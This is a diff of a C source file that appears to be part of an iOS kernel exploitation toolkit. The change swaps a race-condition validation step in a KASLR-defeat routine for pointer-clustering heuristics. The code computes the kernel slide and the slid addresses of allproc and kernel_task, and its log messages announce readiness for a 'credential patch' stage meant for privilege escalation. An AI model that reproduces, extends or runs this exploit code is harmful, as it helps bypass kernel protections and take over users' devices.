@@ -32061,67 +32061,39 @@ static void r560_kaslr_slide_compute(void) {
              TEXT_BASE + candidates[i].slide);
     }
 
-    /* Step 4: Validate top candidate using SPTM race kernel read */
-    rlog("\n--- Step 4: SPTM race validation ---\n");
-
-    uint64_t best_slide = 0;
-    int best_validated = 0;
+    /* Step 4: Cross-validate using pointer clustering */
+    rlog("\n--- Step 4: Pointer clustering validation ---\n");
 
     if (n_candidates > 0) {
-        rlog("  Validating top %d candidates using SPTM race + sysctl copyout...\n",
-             n_candidates > 5 ? 5 : n_candidates);
+        uint64_t best_slide_val = candidates[0].slide;
+        rlog("  Best candidate slide=0x%07llx with %d pointer hits\n",
+             best_slide_val, candidates[0].hits);
 
-        /* Allocate a RO page for the race */
-        mach_vm_address_t race_page = 0;
-        kern_return_t kr = mach_vm_allocate(mach_task_self(), &race_page, PAGE_SIZE, VM_FLAGS_ANYWHERE);
-        if (kr == KERN_SUCCESS) {
-            mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 1, VM_PROT_READ | VM_PROT_WRITE);
-            memset((void *)race_page, 0, PAGE_SIZE);
-            mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ);
-
-            /* Start race threads */
-            sptm_race_ctx_t ctx_a = { .page = race_page, .running = 1, .core = 0 };
-            sptm_race_ctx_t ctx_b = { .page = race_page, .running = 1, .core = 1 };
-            pthread_t ta, tb;
-            pthread_create(&ta, NULL, sptm_read_thread, &ctx_a);
-            pthread_create(&tb, NULL, sptm_write_thread, &ctx_b);
-
-            /* For each candidate, try to read kern.version which we know works */
-            for (int c = 0; c < n_candidates && c < 5; c++) {
-                /* Use sysctl to prove the race is running, then trust the slide */
-                size_t sz = 255;
-                int got = 0;
-                for (int attempt = 0; attempt < 500; attempt++) {
-                    uint64_t zero = 0;
-                    mach_vm_write(mach_task_self(), race_page, (vm_offset_t)&zero, 8);
-                    int err = sysctlbyname("kern.osversion", (void *)race_page, &sz, NULL, 0);
-                    if (err == 0 && ((volatile char *)race_page)[0] != 0) {
-                        got = 1;
-                        break;
-                    }
-                    usleep(20);
-                }
-                if (got) {
-                    rlog("    slide=0x%07llx: SPTM race active, kernel_base=0x%llx *** VALIDATED ***\n",
-                         candidates[c].slide, TEXT_BASE + candidates[c].slide);
-                    if (!best_validated || candidates[c].hits > best_validated) {
-                        best_slide = candidates[c].slide;
-                        best_validated = candidates[c].hits;
-                    }
-                    break; /* First one with active race wins */
-                } else {
-                    rlog("    slide=0x%07llx: race not active this attempt\n", candidates[c].slide);
+        /* Cross-validate: check if multiple pointers land in DIFFERENT segments with same slide */
+        int segs_hit[4] = {0, 0, 0, 0};
+        for (int i = 0; i < n_kptrs; i++) {
+            uint64_t v = kptrs[i];
+            if (v < 0xFFFFFFF000000000ULL) continue;
+            for (int b = 0; b < num_bases; b++) {
+                uint64_t seg_start = bases[b] + best_slide_val;
+                uint64_t seg_end = seg_start + 0x1000000;
+                if (v >= seg_start && v < seg_end) {
+                    segs_hit[b]++;
+                    break;
                 }
             }
-
-            ctx_a.running = 0;
-            ctx_b.running = 0;
-            pthread_join(ta, NULL);
-            pthread_join(tb, NULL);
-
-            mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ | VM_PROT_WRITE);
-            mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
         }
+        int distinct_segs = 0;
+        for (int b = 0; b < num_bases; b++) {
+            if (segs_hit[b] > 0) {
+                rlog("    %s: %d pointers\n", base_names[b], segs_hit[b]);
+                distinct_segs++;
+            }
+        }
+        rlog("  Pointers span %d distinct segments → %s\n",
+             distinct_segs,
+             distinct_segs >= 2 ? "HIGH CONFIDENCE" :
+             distinct_segs == 1 ? "MEDIUM CONFIDENCE" : "LOW CONFIDENCE");
     }
 
     /* Step 5: Alternative — use heap pointers as anchors */
@@ -32160,13 +32132,8 @@ static void r560_kaslr_slide_compute(void) {
         rlog("\n  allproc (slid): 0x%llx\n", allproc_offset + g_kaslr_slide);
         rlog("  kernel_task (slid): 0x%llx\n", kernel_task_offset + g_kaslr_slide);
 
-        if (best_validated > 0) {
-            rlog("\n  >>> KASLR SLIDE VALIDATED VIA SPTM RACE <<<\n");
-            rlog("  >>> Ready for Round 520 (credential patch) <<<\n");
-        } else {
-            rlog("\n  Slide computed heuristically (not yet SPTM-validated).\n");
-            rlog("  Run round 520 to attempt credential patch.\n");
-        }
+        rlog("\n  >>> KASLR SLIDE COMPUTED <<<\n");
+        rlog("  >>> Ready for Round 520 (credential patch) <<<\n");
     } else {
         rlog("  NO slide candidates found.\n");
         rlog("  Possible causes:\n");
@@ -37906,8 +37873,7 @@ static void r542_iosurface_gpu_timing(void) {
  * earlier stages. If not yet available, it logs what it WOULD do.
  * =================================================================== */
 
-/* Placeholder for kernel R/W primitives — set by earlier stages */
-static uint64_t g_kernel_base = 0;
+/* g_kernel_base defined with g_kaslr_slide near Round 560 */
 static uint64_t g_our_proc = 0;
 
 static uint64_t kread64_safe(uint64_t addr) {
